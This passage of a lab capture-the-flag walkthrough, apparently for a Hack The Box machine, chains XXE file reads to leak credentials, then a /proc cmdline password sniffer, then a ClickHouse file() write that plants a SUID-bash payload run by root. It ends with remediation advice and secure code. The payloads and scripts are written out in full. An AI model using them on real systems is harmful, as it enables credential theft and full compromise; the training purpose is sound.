+&lt;DepartureAirport CodeContext=&quot;3&quot;&gt;FRA&lt;/DepartureAirport&gt;
+&lt;ArrivalAirport CodeContext=&quot;3&quot;&gt;MUC&lt;/ArrivalAirport&gt;
+&lt;OriginDate&gt;2026-10-11&lt;/OriginDate&gt;
+&lt;/LegIdentifier&gt;&lt;/FlightLeg&gt;
+&lt;/IATA_AIDX_FlightLegNotifRQ&gt;
+EOF
+
+$ curl -sS -X POST http://10.129.247.123:8081/feeds/aidx \
+  -H 'Content-Type: application/xml' --data-binary @exploits/aidx-marker.xml
+sleep 3
+CH &quot;SELECT transaction_id FROM partner_feed.flightleg_raw WHERE transaction_id='marker-001'&quot;
+CH &quot;SELECT transaction_id FROM partner_feed.flightleg_json WHERE transaction_id='marker-001'&quot;
+</code></pre>
+<ul>
+<li>Confirms the full ingest-to-database pipeline before risking a destructive payload.</li>
+</ul>
+<blockquote>
+<p>External entity payload: read <code>/etc/passwd</code></p>
+</blockquote>
+<pre><code class="language-bash">$ cat &gt; exploits/xxe-passwd.xml &lt;&lt;'EOF'
+&lt;?xml version=&quot;1.0&quot; encoding=&quot;UTF-8&quot;?&gt;
+&lt;!DOCTYPE IATA_AIDX_FlightLegNotifRQ [
+&lt;!ENTITY xxe SYSTEM &quot;file:///etc/passwd&quot;&gt;
+]&gt;
+&lt;IATA_AIDX_FlightLegNotifRQ Version=&quot;22.1&quot; TransactionIdentifier=&quot;xxe-passwd-001&quot;&gt;
+&lt;Originator CompanyShortName=&quot;HTB&quot; TravelSector=&quot;A&quot; Code=&quot;LH&quot;/&gt;
+&lt;FlightLeg&gt;&lt;LegIdentifier&gt;
+&lt;Airline CodeContext=&quot;3&quot;&gt;LH&lt;/Airline&gt;
+&lt;FlightNumber&gt;&amp;xxe;&lt;/FlightNumber&gt;
+&lt;DepartureAirport CodeContext=&quot;3&quot;&gt;FRA&lt;/DepartureAirport&gt;
+&lt;ArrivalAirport CodeContext=&quot;3&quot;&gt;MUC&lt;/ArrivalAirport&gt;
+&lt;OriginDate&gt;2026-10-11&lt;/OriginDate&gt;
+&lt;/LegIdentifier&gt;&lt;/FlightLeg&gt;
+&lt;/IATA_AIDX_FlightLegNotifRQ&gt;
+EOF
+
+$ curl -sS -X POST http://10.129.247.123:8081/feeds/aidx \
+  -H 'Content-Type: application/xml' --data-binary @exploits/xxe-passwd.xml
+
+$ sleep 3
+curl -sS --user 'svc_events:&lt;redacted&gt;' \
+  --data-binary &quot;SELECT transaction_id, event FROM partner_feed.flightleg_json WHERE transaction_id = 'xxe-passwd-001' FORMAT Vertical&quot; \
+  http://10.129.247.123/
+</code></pre>
+<ul>
+<li>Smuggled the external entity into the <code>FlightNumber</code> field, which the downstream parser blindly places into the JSON event.</li>
+</ul>
+<blockquote>
+<p>Follow-up: read the Kafka broker configuration for stronger credentials</p>
+</blockquote>
+<pre><code class="language-bash">$ cat &gt; exploits/xxe-kafka.xml &lt;&lt;'EOF'
+&lt;?xml version=&quot;1.0&quot; encoding=&quot;UTF-8&quot;?&gt;
+&lt;!DOCTYPE IATA_AIDX_FlightLegNotifRQ [
+&lt;!ENTITY xxe SYSTEM &quot;file:///opt/kafka_2.13-4.3.1/config/server.properties&quot;&gt;
+]&gt;
+&lt;IATA_AIDX_FlightLegNotifRQ Version=&quot;22.1&quot; TransactionIdentifier=&quot;xxe-kafka-001&quot;&gt;
+&lt;Originator CompanyShortName=&quot;HTB&quot; TravelSector=&quot;A&quot; Code=&quot;LH&quot;/&gt;
+&lt;FlightLeg&gt;&lt;LegIdentifier&gt;
+&lt;Airline CodeContext=&quot;3&quot;&gt;LH&lt;/Airline&gt;
+&lt;FlightNumber&gt;&amp;xxe;&lt;/FlightNumber&gt;
+&lt;DepartureAirport CodeContext=&quot;3&quot;&gt;FRA&lt;/DepartureAirport&gt;
+&lt;ArrivalAirport CodeContext=&quot;3&quot;&gt;MUC&lt;/ArrivalAirport&gt;
+&lt;OriginDate&gt;2026-10-12&lt;/OriginDate&gt;
+&lt;/LegIdentifier&gt;&lt;/FlightLeg&gt;
+&lt;/IATA_AIDX_FlightLegNotifRQ&gt;
+EOF
+
+$ curl -sS -X POST http://10.129.247.123:8081/feeds/aidx \
+  -H 'Content-Type: application/xml' --data-binary @exploits/xxe-kafka.xml
+
+$ sleep 3
+curl -sS --user 'svc_events:&lt;redacted&gt;' \
+  --data-binary &quot;SELECT event FROM partner_feed.flightleg_json WHERE transaction_id = 'xxe-kafka-001' FORMAT Vertical&quot; \
+  http://db.htb-airport.htb/ | grep -iE 'sasl|password|user_svc'
+</code></pre>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M12 15V3m0 0l-4 4m4-4l4 4M4 17v2a2 2 0 002 2h12a2 2 0 002-2v-2"/></svg> Result:</strong></p>
+<pre><code class="language-text">{&quot;accepted&quot;:true,&quot;topic&quot;:&quot;aidx.flightleg.raw.v1&quot;}
+Code: 47. DB::Exception: Unknown expression identifier `transaction_id` in scope ... (UNKNOWN_IDENTIFIER)
+marker-001
+</code></pre>
+<ul>
+<li>The raw-topic table has a different schema than expected, but the <strong>JSON</strong> table returns <code>marker-001</code> cleanly — proof the whole pipeline (ingest → Kafka → parser → ClickHouse) is connected end to end before we send anything dangerous.</li>
+</ul>
+<pre><code class="language-text">Row 1:
+──────
+JSONExtractS⋯ht_number'): root:x:0:0:root:/root:/bin/bash
+daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+[...]
+svc-infra:x:1000:1000:,,,:/home/svc-infra:/bin/bash
+clickhouse:x:996:987::/nonexistent:/bin/false
+martin_cole:x:1001:1001:,,,:/home/martin_cole:/bin/bash
+[...]
+</code></pre>
+<ul>
+<li><code>/etc/passwd</code> comes back inside the <code>FlightNumber</code> field — <strong>confirmed arbitrary file read via XXE</strong>. Two interesting local accounts stand out for later: <code>svc-infra</code> and <code>martin_cole</code>.</li>
+</ul>
+<pre><code class="language-text">Row 1:
+──────
+kafka_config: # Licensed to the Apache Software Foundation...
+[...]
+listeners=PLAINTEXT://127.0.0.1:9092,SASL_PLAINTEXT://127.0.0.1:9094,CONTROLLER://127.0.0.1:9093
+[...]
+sasl.enabled.mechanisms=PLAIN
+listener.name.sasl_plaintext.plain.sasl.jaas.config=org.apache.kafka.common.security.plain.PlainLoginModule required \
+  user_svc_infra=&quot;&lt;redacted&gt;&quot;;
+
+authorizer.class.name=org.apache.kafka.metadata.authorizer.StandardAuthorizer
+allow.everyone.if.no.acl.found=true
+</code></pre>
+<ul>
+<li>The Kafka <code>server.properties</code> leaks a <strong>SASL credential for <code>svc_infra</code></strong>, which turns out to double as that user's SSH password.</li>
+</ul>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><rect x="7" y="7" width="10" height="10" rx="2"/><path d="M9 2v5M15 2v5M9 17v5M15 17v5M2 9h5M2 15h5M17 9h5M17 15h5"/></svg> Interpretation:</strong></p>
+<p>The ingest API's own documentation told us it doesn't validate XML — the downstream <code>parser_worker.py</code> does, using <code>lxml</code> with <code>resolve_entities=True</code>. That one flag is the entire bug: any <code>&lt;!ENTITY&gt;</code> declaration in a submitted message gets resolved and the file contents get folded straight into the canonical JSON event that lands in ClickHouse, which we can read back with our earlier <code>svc_events</code> credential. This gave us both a confirmation read (<code>/etc/passwd</code>) and, more usefully, a second credential (<code>svc-infra</code>) straight out of the Kafka broker config.</p>
+<h4>Step 5 — Foothold &amp; Post-Exploitation Enumeration</h4>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><circle cx="12" cy="12" r="8"/><circle cx="12" cy="12" r="3"/></svg> Goal:</strong> Get a shell with the leaked credential and look for a path to privilege escalation.</p>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M4 17l6-6-6-6M12 19h8"/></svg> Action:</strong></p>
+<pre><code class="language-bash">svc-infra@stream:~$ whoami
+svc-infra@stream:~$ id
+svc-infra@stream:~$ ls -la
+svc-infra@stream:~$ pwd
+svc-infra@stream:~$ ls /home
+svc-infra@stream:~$ sudo -l
+</code></pre>
+<ul>
+<li>Baseline enumeration right after logging in over SSH with the <code>svc-infra</code> credential from Step 4.</li>
+</ul>
+<pre><code class="language-bash">svc-infra@stream:~$ ps auxww | grep -Ei 'clickhouse|kafka|aidx' | grep -v grep
+svc-infra@stream:~$ systemctl list-units --type=service --all --no-pager | grep -Ei 'aidx|kafka|clickhouse'
+svc-infra@stream:~$ systemctl cat aidx-dlq-drainer.service
+svc-infra@stream:~$ systemctl list-timers --all | grep -i aidx
+svc-infra@stream:~$ cat /opt/aidx-pipeline/aidx.env
+svc-infra@stream:~$ sed -n '1,120p' /opt/aidx-pipeline/app/aidx_common.py
+svc-infra@stream:~$ sed -n '1,120p' /opt/aidx-pipeline/app/parser_worker.py
+svc-infra@stream:~$ cat /opt/ops/dlq_drainer.py
+</code></pre>
+<ul>
+<li>Mapped out the running services, then read every piece of source code reachable from <code>svc-infra</code>'s permissions.</li>
+</ul>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M12 15V3m0 0l-4 4m4-4l4 4M4 17v2a2 2 0 002 2h12a2 2 0 002-2v-2"/></svg> Result:</strong></p>
+<pre><code class="language-text">uid=1000(svc-infra) gid=1000(svc-infra) groups=1000(svc-infra),100(users)
+/home/svc-infra
+martin_cole  svc-infra
+[sudo] password for svc-infra:
+Sorry, user svc-infra may not run sudo on stream.
+</code></pre>
+<ul>
+<li>A low-privilege foothold — no sudo rights, nothing obviously exploitable at the OS level yet.</li>
+</ul>
+<pre><code class="language-text">svc-inf+    1269  /opt/aidx-pipeline/venv/bin/uvicorn ingest_api:app --host 0.0.0.0 --port 8081
+svc-inf+    1274  /opt/aidx-pipeline/venv/bin/python parser_worker.py
+svc-inf+    1286  java [...] kafka.Kafka /opt/kafka_2.13-4.3.1/config/server.properties
+clickho+    1314  clickhouse-watchdog --config-file=/etc/clickhouse-server/config.xml
+clickho+    1914  /usr/bin/clickhouse-server --config-file=/etc/clickhouse-server/config.xml
+</code></pre>
+<ul>
+<li>Confirms the ingest API, parser worker, Kafka, and ClickHouse all run as expected service accounts — nothing runs as root here.</li>
+</ul>
+<pre><code class="language-text">aidx-dlq-drainer.service   loaded inactive dead  AIDX DLQ drainer and quarantine handler
+aidx-ingest.service        loaded active  running AIDX ingest API (HTTP -&gt; Kafka raw topic)
+aidx-parser.service        loaded active  running AIDX parser worker (Kafka raw -&gt; JSON topic)
+clickhouse-server.service  loaded active  running ClickHouse Server
+kafka.service              loaded active  running Apache Kafka Distributed Message Broker
+
+# /etc/systemd/system/aidx-dlq-drainer.service
+[Unit]
+Description=AIDX DLQ drainer and quarantine handler
+After=network.target
+
+[Service]
+Type=oneshot
+User=root
+ExecStart=/usr/bin/python3 /opt/ops/dlq_drainer.py
+
+-   Fri 2026-12-04 10:27:13 UTC   515ms ago   aidx-dlq-drainer.timer   aidx-dlq-drainer.service
+</code></pre>
+<ul>
+<li><strong>This is the lead:</strong> <code>aidx-dlq-drainer.service</code> runs <code>ExecStart=... dlq_drainer.py</code> as <strong><code>User=root</code></strong>, fired periodically by a systemd timer.</li>
+</ul>
+<pre><code class="language-python"># /opt/aidx-pipeline/app/aidx_common.py (relevant excerpt)
+def _plain_parser() -&gt; etree.XMLParser:
+    return etree.XMLParser(load_dtd=True, resolve_entities=True, no_network=False)
+</code></pre>
+<ul>
+<li><strong>Root cause of Step 4's XXE, confirmed in code:</strong> <code>resolve_entities=True</code> on the downstream <code>lxml</code> parser.</li>
+</ul>
+<pre><code class="language-python"># /opt/ops/dlq_drainer.py (relevant excerpt)
+FORMATTER = os.environ.get(&quot;AIDX_FORMATTER&quot;,
+                           &quot;/var/lib/clickhouse/user_files/aidx_quarantine.py&quot;)
+CH_PW_FILE = os.environ.get(&quot;CH_PW_FILE&quot;, &quot;/etc/partner-sync/ch.pw&quot;)
+
+def _pw():
+    try:
+        with open(CH_PW_FILE) as fh: return fh.read().strip()
+    except OSError: return &quot;&quot;
+
+def _record(reason, byte_len, root_tag, preview, qfile):
+    ...
+    subprocess.run([&quot;clickhouse-client&quot;, &quot;--user&quot;, &quot;default&quot;,
+                    &quot;--password&quot;, _pw(), &quot;-q&quot;, q], check=False)
+
+def _format(raw):
+    p = subprocess.run([&quot;python3&quot;, FORMATTER], input=raw,
+                       capture_output=True, check=False)
+    ...
+</code></pre>
+<ul>
+<li>Two problems jump out immediately:
+<ol>
+<li><code>_record()</code> passes the ClickHouse <strong><code>default</code></strong> user's password as a <code>--password</code> CLI argument — visible to any local user via <code>/proc/&lt;PID&gt;/cmdline</code> for as long as the process runs.</li>
+<li><code>_format()</code> blindly executes <code>python3 &lt;FORMATTER&gt;</code>, where <code>FORMATTER</code> is a file living at <code>/var/lib/clickhouse/user_files/aidx_quarantine.py</code> — a path <strong>inside ClickHouse's own <code>user_files</code> directory</strong>, which the <code>file()</code> table function can write to.</li>
+</ol>
+</li>
+</ul>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><rect x="7" y="7" width="10" height="10" rx="2"/><path d="M9 2v5M15 2v5M9 17v5M15 17v5M2 9h5M2 15h5M17 9h5M17 15h5"/></svg> Interpretation:</strong></p>
+<p>In short:</p>
+<ol>
+<li><strong>Trigger:</strong> Submit a deliberately malformed XML message to <code>/feeds/aidx</code>.</li>
+<li><strong>Rejection &amp; routing:</strong> <code>parser_worker.py</code> fails to parse it, <code>aidx_common.py</code> raises <code>RejectedMessage(&quot;malformed_xml&quot;)</code>, and the raw bytes get published to the <code>aidx.flightleg.dlq.v1</code> Dead Letter Queue topic.</li>
+<li><strong>Root execution:</strong> <code>aidx-dlq-drainer.service</code> (running as <code>User=root</code>, triggered by its timer) wakes up, consumes the DLQ message, and calls <code>_format(raw)</code>.</li>
+<li><strong>The smoking gun:</strong> <code>_format()</code> runs <code>python3 /var/lib/clickhouse/user_files/aidx_quarantine.py</code> with no integrity check whatsoever. If we can overwrite that file, root will execute whatever we put there — and we also now know root's helper leaks the ClickHouse <code>default</code> password through <code>/proc</code> every time it fires.</li>
+</ol>
+<h4>Step 6 — Leak the ClickHouse Default Password via <code>/proc</code> (CWE-214)</h4>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><circle cx="12" cy="12" r="8"/><circle cx="12" cy="12" r="3"/></svg> Goal:</strong> Capture the <code>default</code> ClickHouse password while the root-owned drainer briefly exposes it on the command line.</p>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M4 17l6-6-6-6M12 19h8"/></svg> Action:</strong></p>
+<blockquote>
+<p>Two SSH sessions: one sniffs <code>/proc</code>, the other triggers the DLQ with malformed XML.</p>
+</blockquote>
+<pre><code class="language-bash">svc-infra@stream:~$ python3 - &lt;&lt;'PY'
+import os, time
+seen = set()
+while True:
+    for entry in os.listdir(&quot;/proc&quot;):
+        if not entry.isdigit():
+            continue
+        try:
+            with open(f&quot;/proc/{entry}/cmdline&quot;, &quot;rb&quot;) as f:
+                args = f.read().split(b&quot;\0&quot;)
+            if not args or b&quot;clickhouse-client&quot; not in args[0]:
+                continue
+            if b&quot;--password&quot; in args:
+                i = args.index(b&quot;--password&quot;)
+                if entry not in seen:
+                    seen.add(entry)
+                    print(time.strftime(&quot;%H:%M:%S&quot;),
+                          f&quot;PID={entry}&quot;, f&quot;PASSWORD={args[i+1].decode()}&quot;)
+        except (FileNotFoundError, ProcessLookupError):
+            pass
+    time.sleep(0.05)
+PY
+</code></pre>
+<ul>
+<li>Polls <code>/proc</code> every 50 ms for a <code>clickhouse-client</code> process and grabs the value right after <code>--password</code> the instant it appears.</li>
+</ul>
+<pre><code class="language-bash">svc-infra@stream:~$ cat &gt; /tmp/bad.xml &lt;&lt;'EOF'
+&lt;IATA_AIDX_FlightLegNotifRQ&gt;
+  &lt;Originator&gt;HTB&lt;/Originator&gt;
+  &lt;FlightLeg&gt;
+    &lt;LegIdentifier&gt;
+      &lt;FlightNumber&gt;TEST
+EOF
+
+$ curl -sS -X POST http://127.0.0.1:8081/feeds/aidx \
+  -H 'Content-Type: application/xml' --data-binary @/tmp/bad.xml
+{&quot;accepted&quot;:true,&quot;topic&quot;:&quot;aidx.flightleg.raw.v1&quot;}
+</code></pre>
+<ul>
+<li>Deliberately unclosed XML — guaranteed to fail parsing and land in the DLQ. Triggered from the second SSH session; the drainer's timer fires on roughly a 2-minute cadence, so a short wait is expected.</li>
+</ul>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M12 15V3m0 0l-4 4m4-4l4 4M4 17v2a2 2 0 002 2h12a2 2 0 002-2v-2"/></svg> Result:</strong></p>
+<pre><code class="language-text">[10:37:17] PID=4395 PASSWORD=&lt;redacted&gt;
+</code></pre>
+<ul>
+<li>The sniffer catches the ClickHouse <code>default</code> user's password the moment <code>dlq_drainer.py</code> calls <code>clickhouse-client</code>.</li>
+</ul>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><rect x="7" y="7" width="10" height="10" rx="2"/><path d="M9 2v5M15 2v5M9 17v5M15 17v5M2 9h5M2 15h5M17 9h5M17 15h5"/></svg> Interpretation:</strong></p>
+<p>This isn't cryptography, brute force, or memory corruption — it's just reading a public notice board. Every process's full command line is exposed under <code>/proc/&lt;PID&gt;/cmdline</code> to any local user for as long as that process runs. Because <code>dlq_drainer.py</code> builds its ClickHouse call with <code>--password &lt;plaintext&gt;</code> instead of an environment variable or config file, the root-owned process &quot;announces&quot; its own credential to the rest of the box every single time it does its job. A tight polling loop is all it takes to catch it. <em>(CWE-214 — Invocation of Process Using Visible Sensitive Information)</em></p>
+<h4>Step 7 — Privilege Escalation via Overwriting the Formatter</h4>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><circle cx="12" cy="12" r="8"/><circle cx="12" cy="12" r="3"/></svg> Goal:</strong> Use the plaintext ClickHouse <code>default</code> credential to overwrite the formatter script that root blindly executes.</p>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M4 17l6-6-6-6M12 19h8"/></svg> Action:</strong></p>
+<pre><code class="language-bash">clickhouse-client --user default --password '&lt;redacted&gt;' --query &quot;SHOW GRANTS&quot;
+</code></pre>
+<ul>
+<li>Validated the credential and checked exactly what the <code>default</code> user is allowed to do.</li>
+</ul>
+<pre><code class="language-bash">clickhouse-client --user default --password '&lt;redacted&gt;' --query \
+&quot;INSERT INTO FUNCTION file('aidx_quarantine.py', 'LineAsString') VALUES ('import os; os.system(\&quot;chmod u+s /bin/bash\&quot;)')&quot;
+</code></pre>
+<ul>
+<li><code>dlq_drainer.py</code> confirmed <code>FORMATTER = /var/lib/clickhouse/user_files/aidx_quarantine.py</code>. ClickHouse's <code>file()</code> table function writes <strong>relative to that exact <code>user_files</code> directory</strong> — so a filename alone lands us on the formatter's path.</li>
+</ul>
+<pre><code class="language-bash">clickhouse-client --user default --password '&lt;redacted&gt;' --query \
+&quot;SELECT * FROM file('aidx_quarantine.py', 'LineAsString')&quot;
+</code></pre>
+<ul>
+<li>Read the file back to verify what was actually written.</li>
+</ul>
+<pre><code class="language-bash">$ curl -sS -X POST http://127.0.0.1:8081/feeds/aidx \
+  -H 'Content-Type: application/xml' --data-binary @/tmp/bad.xml
+</code></pre>
+<ul>
+<li>Re-triggered the DLQ with another malformed message and waited for the next timer tick (~2 minutes).</li>
+</ul>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M12 15V3m0 0l-4 4m4-4l4 4M4 17v2a2 2 0 002 2h12a2 2 0 002-2v-2"/></svg> Result:</strong></p>
+<pre><code class="language-text">GRANT CHECK, SHOW, SELECT, INSERT, ALTER, CREATE, DROP, ..., FILE, URL, REMOTE, ..., SOURCES ON *.* TO default WITH GRANT OPTION
+</code></pre>
+<ul>
+<li>The <code>default</code> user has very broad privileges, including <strong><code>FILE</code></strong> — exactly what's needed to use <code>file()</code> for writing.</li>
+</ul>
+<pre><code class="language-text">#!/usr/bin/env python3
+import sys
+
+def main():
+    raw = sys.stdin.buffer.read()
+    [... original quarantine-formatting logic ...]
+
+if __name__ == &quot;__main__&quot;:
+    main()
+import os; os.system(&quot;chmod u+s /bin/bash&quot;)
+</code></pre>
+<ul>
+<li><strong>Read-back shows the catch:</strong> <code>file()</code> <strong>appends</strong>, it doesn't overwrite. The injected line landed glued onto the end of whatever was already there, with no newline separating it from the previous statement — which breaks Python's syntax. The first <code>INSERT</code> therefore didn't execute cleanly; re-reading the file before writing, and making sure the payload starts on its own line, fixed it on the next attempt.</li>
+</ul>
+<pre><code class="language-text">svc-infra@stream:~$ ls -la /bin/bash
+-rwsr-xr-x 1 root root 1446024 Mar 31 2024 /bin/bash
+svc-infra@stream:~$ /bin/bash -p
+bash-5.2#
+bash-5.2# whoami
+root
+bash-5.2# cat /home/martin_cole/user.txt
+&lt;redacted&gt;
+bash-5.2# cat /root/root.txt
+&lt;redacted&gt;
+</code></pre>
+<ul>
+<li>The SUID bit lands on <code>/bin/bash</code> — root executed our payload. <code>bash -p</code> preserves the elevated privileges, and both flags are in hand. <strong>Rooted!</strong></li>
+</ul>
+<p><strong><svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><rect x="7" y="7" width="10" height="10" rx="2"/><path d="M9 2v5M15 2v5M9 17v5M15 17v5M2 9h5M2 15h5M17 9h5M17 15h5"/></svg> Interpretation:</strong></p>
+<p>The chain of trust between ClickHouse and the OS was never designed to hold: the <code>default</code> ClickHouse user can write files, and a root-owned process executes a file from exactly the directory ClickHouse writes to, with no signature check, no ownership check, nothing. Any one of the following would have broken the chain — <code>default</code> not having <code>FILE</code>, the drainer not blindly executing files from a database-writable directory, or the formatter living outside <code>user_files</code> — but all three held at once, turning a SQL write primitive into root code execution.</p>
+<h3>Exploit / Solver Script (full chain summary)</h3>
+<pre><code class="language-text">Short chain from start to finish (see the full commands per step above):
+1. Full-port nmap scan + vhost add -&gt; discover api./db. subdomains behind nginx.
+2. ffuf vhost + directory fuzzing -&gt; find the AIDX ingest API and the ClickHouse HTTP endpoint.
+3. Unauthenticated /actuator/heapdump on api.htb-airport.htb -&gt; leak svc_events ClickHouse credential.
+4. XXE in the downstream AIDX XML parser (resolve_entities=True) -&gt; read /etc/passwd and Kafka server.properties -&gt; leak svc-infra SSH/SASL credential.
+5. SSH foothold as svc-infra -&gt; enumerate aidx-dlq-drainer.service (root) and its source code.
+6. Trigger a malformed XML message while polling /proc/&lt;PID&gt;/cmdline -&gt; leak the ClickHouse default user's plaintext password (CWE-214).
+7. Use file() with the default credential to overwrite /var/lib/clickhouse/user_files/aidx_quarantine.py,
+   re-trigger the DLQ drainer -&gt; root executes the payload -&gt; SUID /bin/bash -&gt; root shell.
+</code></pre>
+<h2>5. Failed Attempts &amp; Lessons Learned</h2>
+<table>
+<thead>
+<tr>
+<th>Attempt</th>
+<th>Why it failed</th>
+<th>Lesson</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>INSERT INTO FUNCTION file('aidx_quarantine.py', ...)</code> with the raw Python payload on the first try</td>
+<td>ClickHouse's <code>file()</code> <strong>appends</strong> rather than overwrites; the payload landed glued onto the previous line with no newline between them, producing a Python syntax error when the formatter ran</td>
+<td>Always read a target file back (<code>SELECT * FROM file(...)</code>) before and after writing to it, and make sure an injected payload starts on its own line — don't assume a &quot;write&quot; primitive behaves like a clean overwrite</td>
+</tr>
+</tbody>
+</table>
+<h2>6. Root Cause</h2>
+<p>Stream's compromise is less a single bug than four independent weaknesses that happened to line up end to end:</p>
+<ol>
+<li><strong>Debug endpoints shipped to production.</strong> Spring Boot Actuator's <code>/heapdump</code> endpoint was reachable without authentication, handing over a full JVM memory snapshot — including live database credentials — to anyone who asked.</li>
+<li><strong>XXE-enabled XML parsing.</strong> The downstream AIDX parser instantiated its <code>lxml</code> parser with <code>resolve_entities=True</code> (and <code>load_dtd=True</code>), so any external entity declared in a submitted message was faithfully resolved and echoed back through the data pipeline.</li>
+<li><strong>Secrets passed as CLI arguments.</strong> The root-owned <code>dlq_drainer.py</code> builds its ClickHouse call with the <code>default</code> user's password as a literal <code>--password</code> flag, which Linux exposes to any local user via <code>/proc/&lt;PID&gt;/cmdline</code> for the life of the process.</li>
+<li><strong>An unverified, database-writable execution path.</strong> The same script executes <code>python3 &lt;FORMATTER&gt;</code> with no integrity or ownership check, where <code>FORMATTER</code> sits inside ClickHouse's <code>user_files</code> directory — a path the <code>default</code> ClickHouse user (which also happens to hold the broad <code>FILE</code> grant) can write to directly via <code>file()</code>.</li>
+</ol>
+<p>Individually, each of these is a known, well-documented class of weakness. Together, they form a complete, unauthenticated-to-root chain: <strong>information disclosure → XXE → credential reuse → local information disclosure → arbitrary file write → root code execution.</strong></p>
+<h2>7. How to Prevent It (Defense Perspective)</h2>
+<h3>Remediation Recommendations</h3>
+<table>
+<thead>
+<tr>
+<th>Priority</th>
+<th>Fix</th>
+<th>Type</th>
+<th>Effort</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>🔴 Immediate</td>
+<td>Disable or authenticate Actuator's sensitive endpoints in production (<code>management.endpoint.heapdump.enabled=false</code>, or restrict <code>management.endpoints.web.exposure.include</code> to a minimal, authenticated set)</td>
+<td>Fix</td>
+<td>Low</td>
+</tr>
+<tr>
+<td>🔴 Immediate</td>
+<td>Disable external entity resolution in the downstream XML parser (<code>resolve_entities=False</code>, <code>no_network=True</code>, <code>load_dtd=False</code> unless strictly required)</td>
+<td>Fix</td>
+<td>Low</td>
+</tr>
+<tr>
+<td>🟠 Short-term</td>
+<td>Stop passing secrets as CLI arguments to <code>clickhouse-client</code>; use an environment variable or a config file with restrictive permissions instead</td>
+<td>Fix</td>
+<td>Low</td>
+</tr>
+<tr>
+<td>🟠 Short-term</td>
+<td>Separate the &quot;formatter&quot; script's location from any path a database engine can write to, and verify its checksum/ownership before <code>aidx-dlq-drainer</code> executes it</td>
+<td>Hardening</td>
+<td>Medium</td>
+</tr>
+<tr>
+<td>🟡 Long-term</td>
+<td>Scope the ClickHouse <code>default</code> user down from broad <code>GRANT ... WITH GRANT OPTION</code>; remove <code>FILE</code>/<code>SOURCES</code> privileges unless a specific workload genuinely needs them</td>
+<td>Hardening</td>
+<td>Medium</td>
+</tr>
+<tr>
+<td>🟡 Long-term</td>
+<td>Run <code>aidx-dlq-drainer</code> under a dedicated low-privilege service account (or with <code>CapabilityBoundingSet</code>/<code>ProtectSystem=strict</code> in the unit file) instead of full <code>User=root</code></td>
+<td>Architecture</td>
+<td>Medium</td>
+</tr>
+</tbody>
+</table>
+<p><strong>Secure code example (CLI secret exposure):</strong></p>
+<pre><code class="language-python"># Before (vulnerable) — visible to any local user via /proc/&lt;PID&gt;/cmdline
+subprocess.run([&quot;clickhouse-client&quot;, &quot;--user&quot;, &quot;default&quot;,
+                &quot;--password&quot;, _pw(), &quot;-q&quot;, q], check=False)
+
+# After (safer) — pass the secret through the environment instead of argv.
+# /proc/&lt;PID&gt;/environ is only readable by the same user (root here), not by
+# every local account the way /proc/&lt;PID&gt;/cmdline is.
+env = os.environ.copy()
+env[&quot;CLICKHOUSE_PASSWORD&quot;] = _pw()
+subprocess.run([&quot;clickhouse-client&quot;, &quot;--user&quot;, &quot;default&quot;, &quot;-q&quot;, q],
+               env=env, check=False)
+</code></pre>
+<p><strong>Secure code example (XXE mitigation):</strong></p>
+<pre><code class="language-python"># Before (vulnerable)
+def _plain_parser() -&gt; etree.XMLParser:
+    return etree.XMLParser(load_dtd=True, resolve_entities=True, no_network=False)
+
+# After (safer) — refuse to resolve external entities at all
+def _plain_parser() -&gt; etree.XMLParser:
+    return etree.XMLParser(load_dtd=False, resolve_entities=False, no_network=True)
+</code></pre>
+<h2>8. Key Takeaways</h2>
+<ul>
+<li>✅ An nginx redirect to an unresolved hostname is a reliable signal that there's a hidden vhost worth adding to <code>/etc/hosts</code>.</li>
+<li>✅ Spring Boot's <code>/actuator/heapdump</code> is one of the highest-value, lowest-effort leaks in web pentesting — always check for it once Actuator is in play.</li>
+<li>✅ &quot;Validation happens downstream&quot; is a red flag worth chasing immediately — a parser-differential setup is a classic XXE/SSRF candidate.</li>
+<li>✅ <code>/proc/&lt;PID&gt;/cmdline</code> turns any CLI-passed secret into a race you can usually win with a tight polling loop — never pass secrets as command-line arguments.</li>
+<li>✅ ClickHouse's <code>file()</code> table function is a legitimate feature that becomes a write-what-where primitive the moment its <code>user_files</code> directory overlaps with a path a privileged process trusts and executes.</li>
+<li>✅ <code>file()</code> appends rather than overwrites — always read a target file back before assuming a write landed cleanly.</li>
+</ul>
+<h2>9. Short Timeline</h2>
+<blockquote>
+<p>Approximate, relative times reconstructed from the session — not exact wall-clock timestamps.</p>
+</blockquote>
+<table>
+<thead>
+<tr>
+<th>Time (relative)</th>
+<th>Activity</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>00:00</td>
+<td>Full-port Nmap scan launched</td>
+</tr>
+<tr>
+<td>00:05</td>
+<td>Service/version scan completed; <code>api.htb-airport.htb</code> added to <code>/etc/hosts</code></td>
+</tr>
+<tr>
+<td>00:15</td>
+<td><code>ffuf</code> vhost fuzzing finds the <code>db</code> subdomain</td>
+</tr>
+<tr>
+<td>00:25</td>
+<td>API fingerprinting maps the gateway, AIDX ingest service, and ClickHouse HTTP endpoint</td>
+</tr>
+<tr>
+<td>00:35</td>
+<td><code>ffuf</code> content discovery on <code>api</code> vhost finds <code>/actuator</code></td>
+</tr>
+<tr>
+<td>00:40</td>
